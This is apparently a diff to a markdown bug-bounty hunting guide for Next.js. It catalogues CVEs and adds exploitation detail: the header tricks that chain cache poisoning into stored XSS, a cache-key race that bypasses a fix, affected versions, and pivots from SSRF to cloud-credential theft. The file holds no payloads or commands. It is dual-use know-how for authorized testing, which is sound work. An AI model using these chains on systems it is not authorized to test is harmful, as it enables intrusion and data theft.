 - **CVE-2025-30218** — middleware `x-middleware-subrequest-id` info leak to third parties.
-- **CVE-2025-57822** — middleware-family auth bypass.
+- **CVE-2025-57822** — middleware processes `Location` only when request headers are reflected into the response → full-read SSRF / 0-click chain primitive (Re:CACHE); <14.2.32 / <15.4.7; demonstrated in Intigriti challenge 0825.
 - **CVE-2024-51479** — root-dir middleware bypass.
 - **CVE-2026-44573** — locale-less data-route middleware bypass — 7.5.
 - **CVE-2026-44574** — dynamic-route query-value auth bypass.
@@ -386,12 +537,12 @@ Distilled from **55 verified CVEs (NVD 2.0 API)** and **15 verified GHSAs (OSV A
 - **CVE-2026-44578** — self-hosted Node SSRF via crafted WebSocket upgrade — 8.6.
 
 **Framework CVEs (cache poisoning / RSC / data route — 10):**
-- **CVE-2024-46982** — cache poisoning of non-dynamic SSR routes (CDN-amplified) — 7.5.
+- **CVE-2024-46982** — `x-now-route-matches` forces SSG classification → internal framework cache stores SSR `pageProps` (DoS) or the reflected payload as `text/html` (stored XSS); chain with unfixed `__nextDataReq` or `/_next/data/{buildId}/` twin — GHSA-gp8f-8m3g-qvj9; zhero "stale elixir" (PortSwigger WHOT-2025 #7); base 7.5, High–Critical when chained to SXSS; 13.5.1–14.2.9, pages router only.
 - **CVE-2025-49826** — ISR revalidation race → cached HTTP 204 — 7.5.
 - **CVE-2025-49005** — HTML→RSC response swap — 7.5.
 - **CVE-2026-44576 / CVE-2026-44582** — RSC cache-variant / cache-busting collision poisoning.
 - **CVE-2026-64647 / CVE-2026-64648** — server-side `fetch()` body cache leak across users.
-- **CVE-2025-32421** — Pages Router `pageProps` race leak.
+- **CVE-2025-32421** — Eclipse batcher race (`/_error-0` cacheKey) bypasses CVE-2024-46982 fix; pageProps HTML returned as `text/html` on concurrent header-only vs header+`__nextDataReq` requests; conditions: enriched `_error` pageProps via `getInitialProps` + external CDN (Fastly) overriding Cache-Control for non-JSON; never-say-never disk path (restart → `revalidate` undefined fails open); GHSA-qpjv-v59x-3qc4; zhero May 2025; <14.2.24 / 15.0.0–15.1.5; patched ≥14.2.24 and ≥15.1.6.
 - **CVE-2026-44572** — RSC data-route leakage.
 - **CVE-2025-59472 / CVE-2026-27979** — PPR resume unbounded body buffering.
 
@@ -434,6 +585,7 @@ This gate prevents "version matches CVE" and "middleware exists" false positives
 - **`hunt-rce`** — Server Action / image-optimizer sinks overlap with generic RCE methodology when a framework bug chains to code execution.
 - **`hunt-ssrf`** — `/_next/image` SSRF follows the same OOB-confirmation rules; chain to **`hunt-ssrf-cloud`** for IMDS credential theft.
 - **`hunt-cache-poison`** — the ISR/RSC/CDN `s-maxage` cache-poisoning classes are shared; chains into persistent stored-XSS-style impact.
+- **`hunt-race-condition`** — Eclipse (CVE-2025-32421) is a classic promise-dedup race; pair with single-packet / parallel-request methodology for other TOCTOU surfaces.
 - **`hunt-xss`** — SVG-image-optimizer XSS and CSP-nonce leakage (cache-poisoned CSP) are client-side halves of this skill.
 - **`hunt-http-smuggling`** — CVE-2026-29057 rewriting/smuggling and CVE-2024-34350 response-queue-poisoning classes chain with desync methodology.
 - **`hunt-ato` / `hunt-auth-bypass`** — middleware bypass and locale-less data-route bypass are auth-bypass primitives feeding ATO chains.
